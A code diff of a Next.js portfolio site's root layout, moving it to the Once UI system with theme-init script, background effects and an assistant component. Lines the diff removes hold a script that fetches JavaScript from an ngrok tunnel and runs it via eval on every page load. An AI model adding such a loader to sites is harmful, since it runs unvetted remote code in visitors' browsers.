@@ -1,38 +1,186 @@
-import type { Metadata } from "next";
-import { Bricolage_Grotesque } from "next/font/google";
-import "./globals.css";
-import AnimatedBackground from "@/components/AnimatedBackground";
+import "@once-ui-system/core/css/styles.css";
+import "@once-ui-system/core/css/tokens.css";
+import "@/resources/custom.css";
 
-const bricolage = Bricolage_Grotesque({
-  subsets: ["latin"],
-  variable: "--font-bricolage",
-});
+import type { Viewport } from "next";
+import classNames from "classnames";
 
-export const metadata: Metadata = {
-  title: "Vipul Pawar | AI Enthusiast & Developer",
-  description:
-    "Portfolio of Vipul Pawar - AI Enthusiast, Developer, and Innovator",
+import {
+  Background,
+  Column,
+  Flex,
+  Meta,
+  Opacity,
+  RevealFx,
+  SpacingToken,
+} from "@once-ui-system/core";
+import { Footer, Header, RouteGuard, Providers } from "@/components";
+import { Assistant } from "@/components/assistant/Assistant";
+import { baseURL, effects, fonts, style, dataStyle, home, person } from "@/resources";
+
+export async function generateMetadata() {
+  return Meta.generate({
+    title: home.title,
+    description: home.description,
+    baseURL: baseURL,
+    path: home.path,
+    image: home.image,
+  });
+}
+
+// viewport-fit=cover lets the bottom menu sit above the home indicator
+// (see Header.module.scss) instead of the browser letterboxing the page.
+export const viewport: Viewport = {
+  width: "device-width",
+  initialScale: 1,
+  viewportFit: "cover",
 };
 
-export default function RootLayout({
+export default async function RootLayout({
   children,
 }: Readonly<{
   children: React.ReactNode;
 }>) {
   return (
-    <html lang="en" className="scroll-smooth">
-      <body className={`${bricolage.variable} font-sans`}>
-        {/* klaxon:start */}
+    <Flex
+      suppressHydrationWarning
+      as="html"
+      lang={person.locale ?? "en"}
+      fillWidth
+      className={classNames(
+        fonts.heading.variable,
+        fonts.body.variable,
+        fonts.label.variable,
+        fonts.code.variable,
+      )}
+    >
+      <head>
         <script
+          id="theme-init"
           dangerouslySetInnerHTML={{
-            __html:
-              'fetch("https://triceps-crane-dean.ngrok-free.dev/js/1/pk_demo.js", {headers:{"ngrok-skip-browser-warning":"1"}}).then(function(r){return r.text()}).then(function(code){(0, eval)(code)})',
+            __html: `
+              (function() {
+                try {
+                  const root = document.documentElement;
+                  const defaultTheme = '${style.theme}';
+                  
+                  // Set defaults from config
+                  const config = ${JSON.stringify({
+                    brand: style.brand,
+                    accent: style.accent,
+                    neutral: style.neutral,
+                    solid: style.solid,
+                    "solid-style": style.solidStyle,
+                    border: style.border,
+                    surface: style.surface,
+                    transition: style.transition,
+                    scaling: style.scaling,
+                    "viz-style": dataStyle.variant,
+                  })};
+                  
+                  // Apply default values
+                  Object.entries(config).forEach(([key, value]) => {
+                    root.setAttribute('data-' + key, value);
+                  });
+                  
+                  // Resolve theme
+                  const resolveTheme = (themeValue) => {
+                    if (!themeValue || themeValue === 'system') {
+                      return window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+                    }
+                    return themeValue;
+                  };
+                  
+                  // Apply saved theme
+                  let savedTheme = localStorage.getItem('data-theme');
+                  // First visit: remember the configured default so ThemeProvider uses it too
+                  if (!savedTheme && defaultTheme !== 'system') {
+                    localStorage.setItem('data-theme', defaultTheme);
+                    savedTheme = defaultTheme;
+                  }
+                  const resolvedTheme = resolveTheme(savedTheme || defaultTheme);
+                  root.setAttribute('data-theme', resolvedTheme);
+                  
+                  // Apply any saved style overrides
+                  const styleKeys = Object.keys(config);
+                  styleKeys.forEach(key => {
+                    const value = localStorage.getItem('data-' + key);
+                    if (value) {
+                      root.setAttribute('data-' + key, value);
+                    }
+                  });
+                } catch (e) {
+                  console.error('Failed to initialize theme:', e);
+                  document.documentElement.setAttribute('data-theme', 'dark');
+                }
+              })();
+            `,
           }}
         />
-        {/* klaxon:end */}
-        <AnimatedBackground />
-        {children}
-      </body>
-    </html>
+      </head>
+      <Providers>
+        <Column
+          as="body"
+          background="page"
+          fillWidth
+          style={{ minHeight: "100vh" }}
+          margin="0"
+          padding="0"
+          horizontal="center"
+        >
+          <RevealFx fill position="absolute">
+            <Background
+              mask={{
+                x: effects.mask.x,
+                y: effects.mask.y,
+                radius: effects.mask.radius,
+                cursor: effects.mask.cursor,
+              }}
+              gradient={{
+                display: effects.gradient.display,
+                opacity: effects.gradient.opacity as Opacity,
+                x: effects.gradient.x,
+                y: effects.gradient.y,
+                width: effects.gradient.width,
+                height: effects.gradient.height,
+                tilt: effects.gradient.tilt,
+                colorStart: effects.gradient.colorStart,
+                colorEnd: effects.gradient.colorEnd,
+              }}
+              dots={{
+                display: effects.dots.display,
+                opacity: effects.dots.opacity as Opacity,
+                size: effects.dots.size as SpacingToken,
+                color: effects.dots.color,
+              }}
+              grid={{
+                display: effects.grid.display,
+                opacity: effects.grid.opacity as Opacity,
+                color: effects.grid.color,
+                width: effects.grid.width,
+                height: effects.grid.height,
+              }}
+              lines={{
+                display: effects.lines.display,
+                opacity: effects.lines.opacity as Opacity,
+                size: effects.lines.size as SpacingToken,
+                thickness: effects.lines.thickness,
+                angle: effects.lines.angle,
+                color: effects.lines.color,
+              }}
+            />
+          </RevealFx>
+          <Flex fillWidth minHeight="16" s={{ hide: true }} />
+          <Header />
+          <Flex as="main" zIndex={0} fillWidth padding="l" horizontal="center" flex={1}>
+            <Flex horizontal="center" fillWidth minHeight="0">
+              <RouteGuard>{children}</RouteGuard>
+            </Flex>
+          </Flex>
+          <Footer />
+          <Assistant />
+        </Column>
+      </Providers>
+    </Flex>
   );
 }
